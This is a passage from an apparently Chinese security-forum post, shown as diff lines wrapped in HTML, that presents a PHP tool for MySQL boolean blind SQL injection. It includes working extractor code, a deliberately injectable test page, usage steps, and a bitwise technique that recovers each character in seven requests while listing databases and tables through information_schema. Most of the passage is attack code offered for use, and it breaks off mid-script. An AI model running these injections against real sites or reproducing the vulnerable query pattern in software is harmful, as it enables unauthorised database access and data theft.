+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $flagLength ++;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ColumnContent = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach ($columnLength as $lTrim =&gt; $lTrimValue) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach ($lTrimValue as $columnNames =&gt; $columnNamesLength) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for ($i=1; $i &lt;= $columnNamesLength; $i++) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach ($_sum as $key =&gt; $value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $InjectionStatement = '+and+mid((select+'.$columnNames.'+from+'.$dbname.'.'.$tablename.'+limit+'.$lTrim.',1),'.$i.',1)="'.$value.'"'.'+--+';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBTesting = file_get_contents($sqlUrl.$InjectionStatement);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($DBTesting == $okContent){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $ColumnContent[$lTrim][$columnNames] .= $value;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+?&gt;<br>
+&lt;table border=1&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;tbody&gt;&lt;?php echo $dbname.'.'.$tablename.'下的'.implode('/',$columnname).'表';?&gt;&lt;/tbody&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;tr&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;?php foreach($columnname as $k=&gt;$v):?&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;th&gt;&lt;?php echo $v;?&gt;&lt;/th&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;?php endforeach;?&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/tr&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;?php foreach($ColumnContent as $k =&gt; $v):?&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;tr&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;?php foreach($v as $key=&gt;$value):?&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;td&gt;&lt;?php echo $value;?&gt;&lt;/td&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;?php endforeach;?&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;/tr&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;?php endforeach;?&gt;<br>
+&lt;/table&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div>归根到底，复习还是复习，虽然算法比较简单明了，也是需要尝试一遍，花了一些时间实现了0x02所说的编写思路，吐槽一下，代码还是要天天写，很久没写确实写法都不一样了，上述代码是完全通过面向过程编写，都没有封装方法，导致我只实现了get请求的获取方式。<br>
+然后找一处SQL盲注的页面：<div id="code1"><pre><code class="php">&lt;?php<br>
+<br>
+$mysqli = new mysqli('localhost','root','root','选择的数据库',3306);<br>
+if($mysqli -&gt; connect_error){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; die($mysqli -&gt; connect_errno);<br>
+}<br>
+$mysqli -&gt; set_charset('utf8');<br>
+$sql = "SELECT * FROM `user` WHERE id={$_REQUEST['id']}";<br>
+//echo $_REQUEST['id'];<br>
+$res = $mysqli -&gt; query($sql);<br>
+if($res){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $row = $res-&gt;fetch_assoc();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($row){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo 'yes';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo 'no';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'SQL语句错误'.$sql;<br>
+}</code></pre></div>使用说明书：<br>
+1.在21行中填写我们要盲注的站点（注入类型必须为数字型）<br>
+2.在什么都不知道的情况下访问一下该页面。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20062317308e26af2274086796.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20062317308e26af2274086796.png" class="size-full visible animated" width="480px"></a></div><br>
+可以看到完全一一对应<br>
+3.添加参数?dbname=要选择查询的数据库<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200623173130e8a254a33dfe5c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200623173130e8a254a33dfe5c.png" class="size-full visible animated" width="480px"></a></div><br>
+4.紧接着传入参数tablename=要选择查询的表<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231731f538104f6070b20d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231731f538104f6070b20d.png" class="size-full visible animated" width="480px"></a></div><br>
+5.传入参数columnname=字段1,字段2....<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231731ca19abd6c1100407.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231731ca19abd6c1100407.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong><font size="4">0x04 通过Mysql位运算来优化访问频率</font></strong><br>
+我们当然知道上面工具的执行效率，一个字，低！！！然而我们会想到二分法等算法来优化我们的代码。但是这里给大家介绍的是Mysql位运算。<br>
+我们知道二分法是通过ascii码来进行取大取小的，想到ascii码就有趣了。如图：字符a的ASCII码值为97<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231732db0985b6c34d2f5d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231732db0985b6c34d2f5d.png" class="size-full visible animated" width="480px"></a></div><br>
+那么我们看一下它的二进制<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231733d5228ab24401d210.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231733d5228ab24401d210.png" class="size-full visible animated" width="480px"></a></div><br>
+是1100001一共七位字符串，因为ASCII码值1-127，十转二进制255为最大，所以这里不会出现八位的情况。<br>
+那么我们通过substr/mid函数来依次截取二进制的第一位、二进制的第二位、.....、二进制的第七位依次对1进行位运算中的与运算。<br>
+与运算图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231733af62fe559fd835b3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231733af62fe559fd835b3.png" class="size-full visible animated" width="480px"></a></div><br>
+然后通过与运算我们就可以获取到数据的真正二进制数值，下面我们简单获取一下r字符的二进制码。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/20062321470f37f0ec006bc14a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/20062321470f37f0ec006bc14a.png" class="size-full visible animated" width="480px"></a></div><br>
+将每次的结果进行拼接，可以得到r字母的ASCII值的二进制数。<br>
+那么我们进行二进制转换为10进制，ASCII码转字符，即可知道数据的第一位是什么。<br>
+数据表中的每一位字符只需要七次就可以完成，比第一种方式快了许多许多。<br>
+那么我们这里要注意的是，mysql的bin函数结果不够八位前面是没有0字符的，因为我编写脚本踩了坑，导致我盲注了一些非常古怪的字符。。。<br>
+我们通过mysql的lpad函数来进行前面补零，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/200623173468a79b9848e7277d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/200623173468a79b9848e7277d.png" class="size-full visible animated" width="480px"></a></div><br>
+还要注意的是数字类型返回六位二进制，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231734b69e8455f355ce28.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231734b69e8455f355ce28.png" class="size-full visible animated" width="480px"></a></div><br>
+还好MySQL提供了补零函数，不然自己搞起来是真的麻烦。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2006/2006231734eb00d8d124012780.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2006/2006231734eb00d8d124012780.png" class="size-full visible animated" width="480px"></a></div><br>
+整个逻辑搞清楚开始编写位运算盲注代码<br>
+<strong><font size="4">0x05 Mysql位运算盲注代码</font></strong><br>
+这里为了不犯面向过程的错误，封装了几个方法，并且加入了POST请求盲注方式<br>
+代码如下：<div id="code2"><pre><code class="php">&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;title&gt;SQL盲注工具-.-By:T00ls&lt;/title&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;meta charset="utf-8"&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&lt;?php<br>
+ini_set('max_execution_time',0);<br>
+$dbname = isset($_GET['dbname']) ? $_GET['dbname'] : '';<br>
+$tablename = isset($_GET['tablename']) ? $_GET['tablename'] : '';<br>
+$columnname = isset($_GET['columnname']) ? $_GET['columnname'] : '';<br>
+$method = isset($_GET['method']) ? $_GET['method'] : 'get';<br>
+<br>
+$InjectionUrl = 'http://www.phptest.com/6.php?id=1';&nbsp; &nbsp; &nbsp; &nbsp; /* 如果遇到字符型SQL注入请在id前面添加单引号闭合 !!!*/<br>
+<br>
+if($method == 'post'){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $data = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'id'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; '1{\'_T00ls_}',&nbsp; &nbsp; &nbsp; &nbsp; /* {XXX_T00ls_} 如果遇到字符串型SQL注入，请将XXX部分改为单引号自行闭合 !!!*/<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'pass'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; 'admin888'<br>
+&nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $okContentData = $data;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function sendValue($sql){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $data,$InjectionUrl;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tempData = $data;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach ($tempData as $key =&gt; $value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; preg_match('/\{.*?_T00ls_\}/', $value,$match);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($match[0]){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tempData[$key] = str_replace('_T00ls_', $sql, $value).' -- \\';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tempData[$key] = str_replace('{', '', $tempData[$key]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tempData[$key] = str_replace('}', '', $tempData[$key]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //echo $tempData[$key].'&lt;br&gt;';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $requestBody = http_build_query($tempData);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $option = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'http'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'method'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; 'POST',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'header'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; "Content-type: application/x-www-form-urlencoded\r\n"."Content-Length: " . mb_strlen($requestBody),<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'content'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; $requestBody<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $context = stream_context_create($option);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $response = file_get_contents($InjectionUrl,false,$context);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $response;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach ($okContentData as $key =&gt; $value) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; preg_match('/\{.*?_T00ls_\}/', $value,$okmatch);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($okmatch[0]){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $okContentData[$key] = str_replace($okmatch[0], '', $value);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ok_requestBody = http_build_query($okContentData);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ok_option = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'http'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'method'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; 'POST',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'header'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; "Content-type: application/x-www-form-urlencoded\r\n"."Content-Length: " . mb_strlen($ok_requestBody),<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'content'&nbsp; &nbsp; &nbsp; &nbsp; =&gt;&nbsp; &nbsp; &nbsp; &nbsp; $ok_requestBody<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ok_context = stream_context_create($ok_option);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $okContent = file_get_contents($InjectionUrl,false,$ok_context);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //echo $okContent;exit;<br>
+}else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function sendValue($sql){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $InjectionUrl;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $Url = $InjectionUrl.$sql.' -- \\';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $result = file_get_contents($Url);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $result;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $okContent = file_get_contents($InjectionUrl.'+--+');<br>
+}<br>
+<br>
+<br>
+if(!$dbname){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $DBCount = 1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while(true){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $InjectionStatement = ' and (SELECT count(SCHEMA_NAME) FROM information_schema.schemata)='.$DBCount;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(sendValue($InjectionStatement) == $okContent){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBCount ++;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $DBEveryLength = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for ($limit=0; $limit &lt; $DBCount; $limit++) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBLength = 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(true){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $InjectionStatement = " and length((SELECT SCHEMA_NAME FROM information_schema.schemata limit {$limit},1))={$DBLength}";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(sendValue($InjectionStatement) == $okContent){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBLength ++;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBEveryLength[] = $DBLength;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $DBEveryString = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach ($DBEveryLength as $limit =&gt; $maxLength) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($substr = 1; $substr &lt;= $maxLength; $substr++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $str = '0';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for ($count=1; $count &lt;= 7; $count++) { <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; /*$InjectionStatement = " and substr(bin(ord(substr((SELECT SCHEMA_NAME FROM information_schema.schemata limit {$limit},1),{$substr},1))),{$count},1)%261";*/<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $InjectionStatement = " and substr(lpad(bin(ord(substr((SELECT SCHEMA_NAME FROM information_schema.schemata limit {$limit},1),{$substr},1))),7,0),{$count},1)%261";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(sendValue($InjectionStatement) == $okContent){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $str .= 1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $str .= 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $DBEveryString[$limit] .= chr(bindec($str));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $DBName = implode('&lt;br&gt;',$DBEveryString);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; die('盲注完成，当前数据库名称有：&lt;br&gt;'.$DBName);<br>
+}<br>
+<br>
+if(!$tablename){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $tableCount = 1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; while(true){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $InjectionStatement = " and (SELECT COUNT(table_name) FROM information_schema.tables WHERE table_schema='{$dbname}')={$tableCount}";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(sendValue($InjectionStatement) == $okContent){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; break;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tableCount ++;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
